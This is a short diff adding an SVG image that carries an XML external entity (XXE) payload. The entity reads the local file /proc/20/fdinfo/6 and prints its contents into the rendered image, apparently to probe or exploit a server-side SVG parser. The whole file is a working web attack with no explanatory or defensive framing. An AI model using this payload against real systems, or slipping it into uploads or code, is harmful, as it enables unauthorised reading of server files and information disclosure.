@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/20/fdinfo/6">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="3000" height="140">
+<rect width="3000" height="140" fill="white"/>
+<text x="6" y="40" font-size="20" font-family="monospace" fill="black">pid20_fdinfo6: &xxe;</text>
+</svg>
